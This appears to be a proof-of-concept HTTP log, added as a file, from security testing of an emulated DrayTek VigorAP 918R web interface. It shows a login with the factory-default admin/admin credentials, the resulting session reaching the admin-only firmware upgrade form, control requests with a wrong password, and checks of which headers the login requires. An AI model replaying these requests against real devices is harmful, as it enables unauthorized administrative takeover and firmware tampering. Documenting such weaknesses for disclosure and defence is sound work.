@@ -1,0 +1,209 @@
+# target: 127.0.0.1:47145 -> (QEMU user-net hostfwd) -> guest br0 192.168.1.15:80, vendor /bin/goahead of VigorAP 918R v1.4.9
+
+### 1. unauthenticated: GET /login.asp
+> GET /login.asp HTTP/1.1
+> Host: 192.168.1.15
+> User-Agent: poc-b12-09
+> Accept: */*
+< HTTP 200 OK   [2443 body bytes, 2.37 s]
+< Date: Mon Dec 28 11:53:53 2026
+< Server: 
+< Pragma: no-cache
+< Cache-Control: no-cache
+< Content-type: text/html
+<--- body ---
+<!DOCTYPE html>
+<html>
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Login Page</title>
+    <meta http-equiv="Pragma" content="no-cache">
+    <meta http-equiv="Expires" content="-1">
+    <link rel="stylesheet" href="/vendor/dist/css/reset.min.css">
+    <link href="/vendor/bootstrap/css/bootstrap.min.css" rel="stylesheet">
+	<link href="/vendor/dist/css/base.min.css" rel="stylesheet">
+    <link href="/vendor/dist/css/login.min.css?g1719_3fb086fe63" rel="stylesheet">
+    <link rel="stylesheet" type="text/css" href="/vendor/dist/css/animate.min.css"/>
+	<script src="/vendor/angular/angular.min.js"></script>
+</head>
+<body class="ng-cloak"  ng-app="LoginApp">
+	<div class="wrapper">
+    	<div class="phone-view"></div>
+		<div class="login-container" ng-controller="LoginController">
+			<div class="row">
+				<div class="col-lg-6 col-sm-6 logo-block">
+					<div class="btn-group">
+						<img src="/image/draytek_logo.svg" height="36" class="animated fadeInUp">
+						<div lang="en" class="product_name">VigorVigorAP</div>
+					</div>
+				</div>
+				<div class="col-lg-6 col-sm-6 logo-block form-block">
+					<div class="login-block">
+                        <div class="input-container">
+            				<input class="login-input" required type="text" maxlength="128" ng-model="sUserName">
+                            <label class="label-text" for="">User Name</label>
+                        </div>
+                        <div class="input-container">
+        				    <input class="login-input" required type="{{togglePSW ? 'text' : 'password'}}" maxlength="128" ng-model="sSysPass" ng-keyup="$event.keyCode == 13 ? submitPara() : ge">
+							<label class="label-text" for="">Password</label>
+							<label class="password-toggle" for="dispaly-check">
+								<i class="{{togglePSW ? 'icon-ic_eyeslash' : 'icon-ic_eye'}}"></i>
+								<input type="checkbox" class="hidden" id="dispaly-check" ng-model="togglePSW">
+							</label>
+                        </div>
+        				<button type="login" class="btn login-btn" ng-click="submitPara()">Login</button>
+        				<input type=hidden name=isPC value=0>
+					</div>
+				</div>
+			</div>
+			<div class="license">
+				<div class="col-sm-12">Copyright &copy; 2018 DrayTek Corp</div>
+			</div>
+		</div>
+	</div>
+	<script src="/vendor/dist/js/login.min.js"></script>
+</body>
+</html>
+
+<--- end of body ---
+
+### 2. unauthenticated: GET /adm/upload_firmware.asp (expect redirect to the login page)
+> GET /adm/upload_firmware.asp HTTP/1.1
+> Host: 192.168.1.15
+> User-Agent: poc-b12-09
+> Accept: */*
+< HTTP 302 Redirect   [0 body bytes, 0.03 s]
+< Server: 
+< Date: Mon Dec 28 11:53:55 2026
+< Pragma: no-cache
+< Cache-Control: no-cache
+< Content-Type: text/html
+< X-Frame-Options: SAMEORIGIN
+< Location: /login.asp
+
+### 3. PoC login: POST /goform/wlogin  sUserName=admin sSysPass=admin (factory default)
+> POST /goform/wlogin HTTP/1.1
+> Host: 192.168.1.15
+> User-Agent: Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/126.0 Safari/537.36
+> Accept: application/json, text/plain, */*
+> Content-Type: application/x-www-form-urlencoded; charset=utf-8
+> Referer: http://192.168.1.15/login.asp
+> Origin: http://192.168.1.15
+> X-Requested-With: XMLHttpRequest
+> (body, 37 bytes) sUserName=admin&sSysPass=admin&isPC=1
+< HTTP 200 OK   [0 body bytes, 0.22 s]
+< Pragma: no-cache
+< Location: /
+< Set-Cookie: SESSION_ID_VIGOR=B7D290171C7E2C2E05586DAC
+
+### 4. with that session: GET /adm/upload_firmware.asp (admin-only page)
+> GET /adm/upload_firmware.asp HTTP/1.1
+> Host: 192.168.1.15
+> User-Agent: Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/126.0 Safari/537.36
+> Accept: */*
+> Cookie: SESSION_ID_VIGOR=B7D290171C7E2C2E05586DAC
+< HTTP 302 Found   [8589 body bytes, 0.45 s]
+< Date: Mon Dec 28 11:53:56 2026
+< Location: /adm/adminpwd.asp
+< Server: 
+< Pragma: no-cache
+< Cache-Control: no-cache
+< Content-type: text/html
+<--- body: 8589 bytes; lines matching the upgrade form: ---
+< | <title>Firmware Upgrade</title>
+< | <h1 id="uploadTitle">Firmware Upgrade</h1>
+< | <form method="post" name="UploadFirmware" action="/cgi-bin/upload.cgi" enctype="multipart/form-data">
+< | <h2 id="uploadFW" class="title">Firmware Upgrade</h2>
+< | <td><input name="filename" size="60" maxlength="256" type="file"> </td>
+
+### 5. with that session: GET /adm/adminpwd.asp (first-login password reminder page)
+> GET /adm/adminpwd.asp HTTP/1.1
+> Host: 192.168.1.15
+> User-Agent: Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/126.0 Safari/537.36
+> Accept: */*
+> Cookie: SESSION_ID_VIGOR=B7D290171C7E2C2E05586DAC
+< HTTP 200 OK   [11398 body bytes, 0.02 s]
+< Date: Mon Dec 28 11:53:56 2026
+< Server: 
+< Pragma: no-cache
+< Cache-Control: no-cache
+< Content-type: text/html
+<--- body: 11398 bytes; lines matching the upgrade form: ---
+< | <title>Administration Password</title>
+
+### 6. with that session: GET /home_frame.asp
+> GET /home_frame.asp HTTP/1.1
+> Host: 192.168.1.15
+> User-Agent: Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/126.0 Safari/537.36
+> Accept: */*
+> Cookie: SESSION_ID_VIGOR=B7D290171C7E2C2E05586DAC
+< HTTP 200 OK   [6008 body bytes, 0.03 s]
+< Date: Mon Dec 28 11:53:56 2026
+< Server: 
+< Pragma: no-cache
+< Cache-Control: no-cache
+< Content-type: text/html
+<--- body: 6008 bytes; lines matching the upgrade form: ---
+< | <title>VigorVigorAP VigorVigorAP</title>
+
+### 7. control: wrong password (same headers, fresh connection)
+> POST /goform/wlogin HTTP/1.1
+> Host: 192.168.1.15
+> User-Agent: Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/126.0 Safari/537.36
+> Accept: application/json, text/plain, */*
+> Content-Type: application/x-www-form-urlencoded; charset=utf-8
+> Referer: http://192.168.1.15/login.asp
+> Origin: http://192.168.1.15
+> X-Requested-With: XMLHttpRequest
+> (body, 49 bytes) sUserName=admin&sSysPass=NotTheDefault-123&isPC=1
+< HTTP 200 OK   [0 body bytes, 0.07 s]
+< Pragma: no-cache
+< Location: /
+< Set-Cookie: SESSION_ID_VIGOR=
+
+### 8. control: GET /adm/upload_firmware.asp with the wrong-password session
+> GET /adm/upload_firmware.asp HTTP/1.1
+> Host: 192.168.1.15
+> User-Agent: Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/126.0 Safari/537.36
+> Accept: */*
+> Cookie: SESSION_ID_VIGOR=
+< HTTP 302 Redirect   [0 body bytes, 0.01 s]
+< Server: 
+< Date: Mon Dec 28 11:53:56 2026
+< Pragma: no-cache
+< Cache-Control: no-cache
+< Content-Type: text/html
+< X-Frame-Options: SAMEORIGIN
+< Location: /login.asp
+
+### 9a. header check: same login without Referer/Origin/X-Requested-With
+> POST /goform/wlogin HTTP/1.1
+> Host: 192.168.1.15
+> User-Agent: Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/126.0 Safari/537.36
+> Accept: application/json, text/plain, */*
+> Content-Type: application/x-www-form-urlencoded; charset=utf-8
+> (body, 37 bytes) sUserName=admin&sSysPass=admin&isPC=1
+< HTTP 302 Redirect   [0 body bytes, 0.01 s]
+< Server: 
+< Date: Mon Dec 28 11:53:56 2026
+< Pragma: no-cache
+< Cache-Control: no-cache
+< Content-Type: text/html
+< X-Frame-Options: SAMEORIGIN
+< Location: /autherror2.asp
+
+### 9b. header check: same login with a non-browser User-Agent (Referer kept)
+> POST /goform/wlogin HTTP/1.1
+> Host: 192.168.1.15
+> User-Agent: poc-b12-09
+> Accept: application/json, text/plain, */*
+> Content-Type: application/x-www-form-urlencoded; charset=utf-8
+> Referer: http://192.168.1.15/login.asp
+> Origin: http://192.168.1.15
+> X-Requested-With: XMLHttpRequest
+> (body, 37 bytes) sUserName=admin&sSysPass=admin&isPC=1
+< HTTP 200 OK   [0 body bytes, 0.07 s]
+< Pragma: no-cache
+< Location: /
+< Set-Cookie: SESSION_ID_VIGOR=A77E5894E7F35331D263AFC3
